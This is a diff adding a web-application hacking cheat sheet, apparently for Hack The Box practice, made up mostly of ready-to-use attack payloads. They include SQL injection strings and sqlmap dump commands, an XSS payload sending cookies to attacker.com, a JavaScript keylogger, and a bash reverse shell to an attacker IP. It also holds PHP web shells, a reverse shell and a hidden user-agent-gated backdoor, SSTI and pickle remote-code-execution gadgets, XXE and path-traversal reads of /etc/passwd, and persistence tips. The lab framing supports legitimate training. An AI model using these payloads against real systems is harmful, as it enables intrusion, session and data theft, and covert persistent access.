@@ -1,0 +1,343 @@
+---
+title: 'Web Application Hacking'
+description: 'Comprehensive guide to web application vulnerabilities, exploitation techniques, and security testing'
+icon: 'globe'
+---
+
+# Web Application Hacking
+
+Web applications are prime targets for penetration testing due to their accessibility and complexity. This guide covers common web vulnerabilities and exploitation techniques found in HTB machines.
+
+## Initial Reconnaissance
+
+### Directory Enumeration
+
+Discover hidden directories and files:
+
+```bash
+# Gobuster directory enumeration
+gobuster dir -u http://target.com -w /usr/share/wordlists/dirb/common.txt -t 50
+
+# Feroxbuster with extensions
+feroxbuster -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt -x php,html,txt
+
+# FFUF for fuzzing
+ffuf -w /usr/share/wordlists/dirb/common.txt -u http://target.com/FUZZ
+```
+
+### Technology Stack Detection
+
+Identify the underlying technologies:
+
+```bash
+# WhatWeb fingerprinting
+whatweb target.com
+
+# Wappalyzer browser extension
+# Manual inspection of headers and source code
+
+# Nmap scripts
+nmap -p 80,443 --script http-enum,http-headers target.com
+```
+
+## Common Web Vulnerabilities
+
+### SQL Injection
+
+Test for SQL injection vulnerabilities:
+
+```bash
+# Manual testing
+' OR 1=1--
+' UNION SELECT null,null,null--
+
+# SQLMap automation
+sqlmap -u "http://target.com/login.php?id=1" --dbs
+sqlmap -u "http://target.com/login.php?id=1" -D database_name --tables
+sqlmap -u "http://target.com/login.php?id=1" -D database_name -T users --dump
+```
+
+### Cross-Site Scripting (XSS)
+
+Test for XSS vulnerabilities:
+
+```javascript
+// Basic XSS payload
+<script>alert('XSS')</script>
+
+// Cookie stealing
+<script>document.location='http://attacker.com/steal.php?cookie='+document.cookie</script>
+
+// Keylogger
+<script>document.onkeypress=function(e){fetch('/log?key='+e.key)}</script>
+```
+
+### Command Injection
+
+Test for command injection:
+
+```bash
+# Basic command injection
+; id
+| id
+`id`
+$(id)
+
+# Reverse shell
+; bash -i >& /dev/tcp/attacker-ip/4444 0>&1
+```
+
+### File Upload Vulnerabilities
+
+Exploit insecure file uploads:
+
+```php
+# PHP reverse shell
+<?php system($_GET['cmd']); ?>
+
+# PHP web shell
+<?php if(isset($_REQUEST['cmd'])){ echo "<pre>"; $cmd = ($_REQUEST['cmd']); system($cmd); echo "</pre>"; die; }?>
+
+# .htaccess bypass
+AddType application/x-httpd-php .jpg
+```
+
+## Authentication Bypass
+
+### Common Techniques
+
+<AccordionGroup>
+<Accordion title="SQL Injection Login Bypass">
+```sql
+' OR '1'='1'--
+' OR '1'='1'
+admin'--
+admin' #
+admin'/*
+```
+</Accordion>
+
+<Accordion title="NoSQL Injection">
+```json
+{"username": {"$ne": null}, "password": {"$ne": null}}
+{"username": {"$regex": ".*"}, "password": {"$regex": ".*"}}
+```
+</Accordion>
+
+<Accordion title="JWT Token Manipulation">
+```bash
+# Change algorithm to none
+# Modify payload claims
+# Weak secret key brute force
+```
+</Accordion>
+</AccordionGroup>
+
+## Advanced Techniques
+
+### Server-Side Template Injection (SSTI)
+
+Test for template injection:
+
+```python
+# Jinja2 (Flask)
+{{7*7}}
+{{config}}
+{{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}
+
+# Twig (PHP)
+{{7*7}}
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+```
+
+### Deserialization Attacks
+
+Exploit insecure deserialization:
+
+```python
+# Python pickle
+import pickle
+import os
+
+class Exploit:
+    def __reduce__(self):
+        return (os.system, ('id',))
+
+payload = pickle.dumps(Exploit())
+```
+
+### XXE (XML External Entity)
+
+Test for XXE vulnerabilities:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<foo>&xxe;</foo>
+```
+
+## Web Shells & Backdoors
+
+### PHP Web Shells
+
+<AccordionGroup>
+<Accordion title="Simple Command Shell">
+```php
+<?php system($_GET['cmd']); ?>
+```
+</Accordion>
+
+<Accordion title="Reverse Shell">
+```php
+<?php
+$ip = 'attacker-ip';
+$port = 4444;
+$sock = fsockopen($ip, $port);
+exec("/bin/sh -i <&3 >&3 2>&3");
+?>
+```
+</Accordion>
+
+<Accordion title="Stealth Shell">
+```php
+<?php
+if(isset($_SERVER['HTTP_USER_AGENT']) && $_SERVER['HTTP_USER_AGENT'] == 'SecretAgent'){
+    system($_GET['cmd']);
+}
+?>
+```
+</Accordion>
+</AccordionGroup>
+
+## Tools of the Trade
+
+### Automated Scanners
+
+<CardGroup cols={2}>
+<Card title="Nikto" icon="search">
+```bash
+nikto -h http://target.com
+```
+</Card>
+
+<Card title="OWASP ZAP" icon="shield">
+```bash
+zap-cli quick-scan -r http://target.com
+```
+</Card>
+
+<Card title="Burp Suite" icon="tool">
+  Manual testing with proxy and scanner
+</Card>
+
+<Card title="Wfuzz" icon="zap">
+```bash
+wfuzz -c -z file,/usr/share/wordlists/dirb/common.txt --hc 404 http://target.com/FUZZ
+```
+</Card>
+</CardGroup>
+
+### Manual Testing Tools
+
+```bash
+# Curl for manual requests
+curl -X POST -d "username=admin&password=admin" http://target.com/login.php
+
+# Netcat for reverse shells
+nc -lvnp 4444
+
+# Python HTTP server
+python3 -m http.server 8000
+```
+
+## Common Payloads
+
+<Steps>
+<Step title="Directory Traversal">
+```bash
+../../../etc/passwd
+..\\..\\..\\windows\\system32\\drivers\\etc\\hosts
+```
+</Step>
+
+<Step title="PHP Filters">
+```php
+php://filter/convert.base64-encode/resource=index.php
+```
+</Step>
+
+<Step title="Log Poisoning">
+```bash
+<?php system($_GET['cmd']); ?>
+```
+</Step>
+
+<Step title="Session Fixation">
+```javascript
+<script>document.cookie="PHPSESSID=123456";</script>
+```
+</Step>
+</Steps>
+
+## Post-Exploitation
+
+### Maintaining Access
+
+<AccordionGroup>
+<Accordion title="Web Backdoors">
+- Upload PHP shells
+- Modify existing files
+- Create .htaccess backdoors
+- Database triggers
+</Accordion>
+
+<Accordion title="Persistence Techniques">
+- Cron jobs for reverse shells
+- Web server configuration changes
+- Database stored procedures
+- File inclusion vulnerabilities
+</Accordion>
+</AccordionGroup>
+
+### Privilege Escalation
+
+```bash
+# Check web server user
+whoami
+id
+
+# Find writable directories
+find / -writable -type d 2>/dev/null
+
+# Check for SUID binaries
+find / -perm -4000 -type f 2>/dev/null
+```
+
+## Practice Machines
+
+<CardGroup cols={3}>
+<Card title="Easy Web Machines" icon="star" href="/writeups/easy-web">
+  Bashed, Shocker, Sunday
+</Card>
+
+<Card title="Medium Web Machines" icon="star" href="/writeups/medium-web">
+  Jar, Writeup, Admirer
+</Card>
+
+<Card title="Hard Web Machines" icon="star" href="/writeups/hard-web">
+  JSON, Control, Multimaster
+</Card>
+</CardGroup>
+
+---
+
+**Key Takeaways:**
+- Always start with thorough enumeration
+- Test for multiple vulnerability types
+- Use both automated and manual testing
+- Understand the underlying technology stack
+- Practice on various HTB machines
+
+**Next Steps:** Set up a local web application testing lab and practice these techniques on vulnerable applications like DVWA, WebGoat, or Juice Shop.
